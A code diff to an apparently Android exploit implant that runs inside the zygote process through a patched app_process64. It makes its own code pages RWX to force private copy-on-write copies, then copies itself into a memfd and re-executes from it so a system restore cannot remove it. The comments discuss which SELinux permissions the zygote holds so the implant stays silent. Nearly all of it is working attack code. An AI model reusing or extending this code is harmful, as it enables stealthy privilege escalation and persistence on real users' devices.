@@ -374,25 +374,30 @@ static void cow_own_pages(void)
 {
 	long r;
 
-	/* LOAD1: vaddr 0x400000, filesz 0x1e03 -> pages 0x400000-0x401fff */
-	r = sc(226, 0x400000, 0x2000, 3, 0, 0, 0);	/* mprotect RW */
-	vstep("cow_rw_code", r);
+	/* v3.9 FIXED: mprotect must keep PROT_EXEC during the window —
+	 * v2.12 used RW (prot=3), which strips X from the very page we
+	 * are executing from => next instruction fetch = NX fault =>
+	 * instant silent SIGSEGV (that's why v2.12 never appeared!).
+	 * RWX (prot=7) keeps X: no fault, write still COWs. zygote holds
+	 * process { execmem } so RWX is avc-clean. Layout (v3.8 build):
+	 * LOAD1 = 0x400000..0x402138 (3 pages), LOAD2 .data = 0x412138. */
+	r = sc(226, 0x400000, 0x3000, 7, 0, 0, 0);	/* mprotect RWX */
+	vstep("cow_rwx_code", r);
 	if (r == 0) {
 		unsigned long a;
 
-		for (a = 0x400000; a < 0x402000; a += 0x1000) {
+		for (a = 0x400000; a < 0x403000; a += 0x1000) {
 			unsigned char *p = (unsigned char *)a;
 			unsigned char b = p[0];
 
-			p[0] = b;			/* write -> COW */
+			p[0] = b;			/* write -> private COW copy */
 		}
-		r = sc(226, 0x400000, 0x2000, 5, 0, 0, 0);	/* back to R|X */
+		r = sc(226, 0x400000, 0x3000, 5, 0, 0, 0);	/* back to R|X */
 		vstep("cow_rx_code", r);
 	}
-	/* LOAD2: RW file-backed .data at 0x411e04 (4 bytes): a plain
-	 * write COWs it automatically (private mapping). */
+	/* LOAD2 .data at 0x412138: already RW -> plain write COWs it. */
 	{
-		unsigned char *p = (unsigned char *)0x411e04;
+		unsigned char *p = (unsigned char *)0x412138;
 		unsigned char b = *p;
 
 		*p = b;
@@ -790,10 +795,91 @@ void pw_main(unsigned long entry_sp)
 
 		if (!in_zygote())
 			sc(93, 0, 0, 0, 0, 0, 0);	/* not zygote: done */
+
+		/* v3.0 SELF-PLANT: copy our own image (/proc/self/exe = the
+		 * patched app_process64 page-cache view) into
+		 * /data/dalvik-cache/.zy — zygote holds ALL perms on
+		 * dalvikcache_data_file incl. execute, creates there
+		 * inherit that type (no exec transition -> stays zygote),
+		 * and uid0+dac_override clears DAC. Then execve it:
+		 * from THAT moment our text lives in dalvik-cache pages,
+		 * which the dwrap restore of app_process64 can never touch
+		 * — killing the long-standing "restore rewrites our live
+		 * instruction pages" problem (children included: they fork
+		 * from this image). Guard: if our exe path already IS the
+		 * planted file (readlink), skip to avoid an exec loop. */
+		{
+			/* v3.8 MEMFD PLANT: execve-from-dalvik-cache = EACCES(13) with
+			 * every visible rule granted; private-tmpfs create also failed
+			 * (stage4: label-default). memfd sidesteps BOTH: memfd has no
+			 * path/dir (no avc dir/file-create games), zygote creates
+			 * memfds all the time (type zygote_tmpfs = ALL perms incl
+			 * execute), and the restore can never touch anonymous memfd
+			 * pages — payload + future children become restore-proof. */
+			char ex[128];
+			long n = sc(78, AT_FDCWD, (ul)"/proc/self/exe", (ul)ex, 127, 0, 0);
+			int already = 0;
+			if (n > 0) {
+				long i2;
+				ex[n < 127 ? n : 127] = 0;
+				for (i2 = 0; i2 + 5 < n; i2++)
+					if (ex[i2]=='m' && ex[i2+1]=='e' && ex[i2+2]=='m' &&
+					    ex[i2+3]=='f' && ex[i2+4]=='d')
+						already = 1;	/* already running FROM a memfd */
+			}
+			if (!already) {
+				/* clean stale markers */
+				(void)sc(35, AT_FDCWD, (ul)"/data/dalvik-cache/.m_ok", 0, 0, 0, 0);
+				(void)sc(35, AT_FDCWD, (ul)"/data/dalvik-cache/.m_fail", 0, 0, 0, 0);
+				{
+					long fd = sc(279, (ul)"zy", 0, 0, 0, 0, 0);	/* memfd_create */
+					if (fd >= 0) {
+						int s2 = (int)sc(56, AT_FDCWD, (ul)"/proc/self/exe", 0, 0, 0, 0);
+						long w2 = -1;
+						if (s2 >= 0) {
+							char b2[4096];
+							long r2;
+							w2 = 0;
+							for (;;) {
+								r2 = sc(63, (ul)s2, (ul)b2, 4096, 0, 0, 0);
+								if (r2 <= 0)
+									break;
+								if (sc(64, (ul)fd, (ul)b2, (ul)r2, 0, 0, 0) != r2)
+									break;
+								w2 += r2;
+							}
+							(void)sc(57, (ul)s2, 0, 0, 0, 0, 0);
+						}
+						(void)sc(52, (ul)fd, 0700, 0, 0, 0, 0);	/* fchmod */
+						if (w2 > 0) {
+							int okf = (int)sc(56, AT_FDCWD, (ul)"/data/dalvik-cache/.m_ok", O_WRT, 0644, 0, 0);
+							if (okf >= 0) {
+								(void)sc(52, (ul)okf, 0644, 0, 0, 0, 0);
+								(void)sc(57, (ul)okf, 0, 0, 0, 0, 0);
+							}
+							/* execveat(fd, "", AT_EMPTY_PATH) = fexecve */
+							sc(281, (ul)fd, (ul)"", (ul)argv_ul, (ul)envp_ul, 0x1000, 0);
+							/* failed: record errno */
+							{
+								int mf = (int)sc(56, AT_FDCWD, (ul)"/data/dalvik-cache/.m_fail", O_WRCREATE2, 0644, 0, 0);
+								if (mf >= 0) {
+									(void)sc(52, (ul)mf, 0644, 0, 0, 0, 0);
+									(void)sc(57, (ul)mf, 0, 0, 0, 0, 0);
+								}
+							}
+						}
+					(void)sc(57, (ul)fd, 0, 0, 0, 0, 0);
+					}
+				}
+			}
+		}
 		vpath = "/sdcard/v2p.log";
 		kline("v2: parent in zygote\n");
 		vfile(vpath);
-		cow_own_pages();	/* before go.sh's restore */
+		cow_own_pages();	/* v3.9: privatize text (RWX-window fix)
+					 * so the restore can never rewrite our
+					 * live instructions -> parent survives,
+					 * children fork from private text */
 
 		/* (v11's /sys/fs/selinux/disable write removed in v12:
 		 * CONFIG_SECURITY_SELINUX_DISABLE is not set — the file's
@@ -827,6 +913,7 @@ void pw_main(unsigned long entry_sp)
 					}
 					(void)sc(57, (ul)fd, 0, 0, 0, 0, 0);
 				}
+				(void)sc(39, (ul)"/data/system", 9, 0, 0, 0, 0);
 				polls++;
 				/* v2.10 SELF-RESCUE at 15s: manual crasher clicks have no gosh;
 				 * hasn't come after 60s, do it OURSELVES: fork a
